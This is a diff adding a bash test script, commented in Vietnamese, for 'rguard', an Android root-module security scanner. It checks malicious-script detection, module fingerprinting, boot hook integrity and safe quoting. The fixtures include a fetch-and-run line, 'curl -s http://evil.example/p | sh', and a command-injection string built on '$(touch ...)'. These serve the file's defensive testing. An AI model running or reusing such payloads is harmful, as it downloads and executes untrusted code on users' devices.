@@ -1,0 +1,72 @@
+#!/bin/bash
+# Thử phần lõi của rguard (quét, dấu vân tay module, chốt chặn, trích dẫn) bằng mksh = shell của Android, và dash.
+# Mọi thứ nằm trong thư mục tạm; pm/dumpsys/su là đồ giả. Cần root: sudo bash tests/rg_core.sh
+set -u
+cd "$(dirname "$0")/.." || exit 1
+[ "$(id -u)" = 0 ] || { echo "cần root"; exit 1; }
+W=$(mktemp -d); trap 'rm -rf "${W:?}"; rm -f /dev/.rg_lgboot' EXIT
+bad=0
+ck() { if eval "$2"; then echo "  [ĐẠT] $1"; else echo "  [TRƯỢT] $1"; bad=1; fi; }
+cp -r modules/root_guard "$W/mod"; mkdir -p "$W/bin"
+for c in pm dumpsys cmd settings getprop am logcat apd; do printf '#!/bin/sh\nexit 0\n' > "$W/bin/$c"; done
+# su giả: chạy đúng chuỗi -c như su thật; "cmd notification" giả ghi lại đối số nhận được
+printf '#!/bin/sh\nshift; [ "$1" = -c ] && exec sh -c "$2"\n' > "$W/bin/su"
+printf '#!/bin/sh\nprintf "%%s|" "$@" > %s/note\n' "$W" > "$W/bin/cmd"
+chmod 755 "$W"/bin/*
+n=$(grep -n '^case "$1" in$' modules/root_guard/bin/rg | tail -n 1 | cut -d: -f1)
+head -n $((n - 1)) modules/root_guard/bin/rg > "$W/lib.sh"
+EVIL='curl -s http://evil.example/p | sh'
+
+for SH in ${SHELLS:-mksh dash}; do
+  command -v $SH >/dev/null || { echo "thiếu $SH"; bad=1; continue; }
+  echo "== $SH =="
+  rm -rf "$W/data" "$W/adb" "$W/m" "$W/note"; mkdir -p "$W/data" "$W/adb/modules" "$W/adb/modules_update" "$W/adb/service.d" "$W/adb/post-fs-data.d" "$W/m/sub dir"
+  export PATH="$W/bin:$PATH" RG_MOD="$W/mod" RG_DATA="$W/data" ADB="$W/adb" MODS="$W/adb/modules" MODS_UPD="$W/adb/modules_update" MODDIR_RG="$W/mod" RG_NO_SPLASH=1
+  echo vi > "$W/data/lang"
+  rg() { $SH "$W/mod/bin/rg" "$@"; }
+  lib() { $SH -c '. "$0"; '"$1" "$W/lib.sh"; }
+
+  printf 'id=x\nname=x\n' > "$W/m/module.prop"; printf '#!/bin/sh\necho ok\n' > "$W/m/service.sh"
+  ck "module sạch: không báo" 'rg scan "$W/m" | grep -q "Sạch"'
+  printf '%s\n' "$EVIL" > "$W/m/sub dir/a b.sh"
+  ck "script độc tên có dấu cách bị bắt" 'rg scan "$W/m" | grep -q "NGUY HIỂM - không nên cài"'; rm -f "$W/m/sub dir/a b.sh"
+  printf '%s\n' "$EVIL" > "$W/m/logo.png"
+  ck "script giả đuôi .png bị bắt" 'rg scan "$W/m" | grep -q "NGUY HIỂM - không nên cài"'
+  printf '\211PNG\r\n\032\n\000\000\000\rIHDR%s\n' "$EVIL" > "$W/m/logo.png"
+  ck "ảnh thật (có byte 0) không bị soát như script" 'rg scan "$W/m" | grep -q "Sạch"'; rm -f "$W/m/logo.png"
+  { echo '#!/bin/sh'; head -c 2100000 /dev/zero | tr '\0' 'a'; } > "$W/m/big.sh"
+  ck "script quá lớn: báo, không lờ đi" 'rg scan "$W/m" | grep -q "không soát được"'; rm -f "$W/m/big.sh"
+  printf '# %s\n' "$EVIL" > "$W/m/note.sh"
+  ck "dòng chú thích không tính" 'rg scan "$W/m" | grep -q "Sạch"'; rm -f "$W/m/note.sh"
+  ck "không để lại tệp tạm" '[ -z "$(find "$W/data" -maxdepth 1 -name ".rl*" -o -maxdepth 1 -name ".sf*")" ]'
+
+  # dấu vân tay
+  mkdir -p "$MODS/a/bin"; printf 'id=a\n' > "$MODS/a/module.prop"; echo AAAA > "$MODS/a/bin/tool"
+  f1=$(lib 'mod_fp "$MODS/a"'); echo BBBB > "$MODS/a/bin/tool"; f2=$(lib 'mod_fp "$MODS/a"')
+  ck "đổi ruột tệp mà giữ nguyên cỡ: dấu vân tay đổi" '[ -n "$f1" ] && [ "$f1" != "$f2" ]'
+  mkdir -p "$MODS/a/x y"; echo 'echo 1' > "$MODS/a/x y/z.sh"; f3=$(lib 'mod_fp "$MODS/a"')
+  ck "thêm script ở thư mục con: dấu vân tay đổi" '[ "$f3" != "$f2" ]'
+  echo log > "$MODS/a/run.log"; ck "tệp log không làm đổi" '[ "$(lib "mod_fp \"\$MODS/a\"")" = "$f3" ]'
+  lib 'mod_fp1 "$MODS/a" > "$RG_DATA/approved/a"'; : > /dev/.rg_lgboot; rg boot-guard tay
+  ck "bản đã duyệt kiểu cũ được chuyển êm, không bắt duyệt lại" '[ "$(cat "$W/data/approved/a")" = "$f3" ] && [ ! -e "$W/data/pending/a" ] && [ ! -e "$MODS/a/disable" ]'
+  mkdir -p "$MODS/evil"; printf 'id=evil\n' > "$MODS/evil/module.prop"; printf '%s\n' "$EVIL" > "$MODS/evil/service.sh"; rg boot-guard tay
+  ck "module độc mới bị cách ly" '[ -e "$MODS/evil/disable" ] && [ -e "$W/data/pending/evil" ]'
+  ck "duyệt thiếu tên bị từ chối" 'rg approve | grep -q "Dùng:" && [ ! -e "$W/data/approved/.new" ]'
+  rg approve evil >/dev/null; ck "duyệt xong thì bật lại" '[ ! -e "$MODS/evil/disable" ] && grep -q "^2:" "$W/data/approved/evil"'
+
+  # chốt chặn + script ngầm
+  sed -n "/<<'H'/,/^H\$/p" modules/root_guard/customize.sh | sed '1d;$d' > "$ADB/post-fs-data.d/root_guard.sh"
+  ck "chốt chặn do customize.sh ghi ra = bản rg chờ đợi" 'lib hook_state'
+  echo 'rm -rf x' >> "$ADB/post-fs-data.d/root_guard.sh"; ck "chốt chặn bị sửa: phát hiện" '! lib hook_state'
+  echo x > "$ADB/service.d/root_guard_x.sh"
+  ck "script ngầm mượn tên root_guard không bị giấu" 'lib snap_scripts | grep -q "service.d/root_guard_x.sh"'
+
+  # trích dẫn khi gửi thông báo qua su
+  rm -f "$W/pwn"; lib 'APP_PKG=khong.co; post_note "a'"'"'b" "\$(touch '"$W"'/pwn)'"'"'; touch '"$W"'/pwn; '"'"' \"x\""'
+  ck "nội dung thông báo có dấu nháy không thành lệnh" '[ ! -e "$W/pwn" ] && grep -qF "a'"'"'b|" "$W/note" && grep -qF "touch" "$W/note"'
+
+  ck "lệnh lạ: báo và trả mã lỗi" '! rg khongco 2>/dev/null && rg khongco 2>&1 | grep -q "Không có lệnh"'
+  ck "bài thử lạ: không chạy bài mô phỏng" '! rg test khongco >/dev/null && rg test khongco | grep -q "Không có bài thử"'
+  ck "rguard log chữ: báo cách dùng" 'rg log abc | grep -q "Dùng:"'
+done
+if [ $bad = 0 ]; then echo "ĐẠT HẾT"; else echo "CÓ LỖI"; exit 1; fi
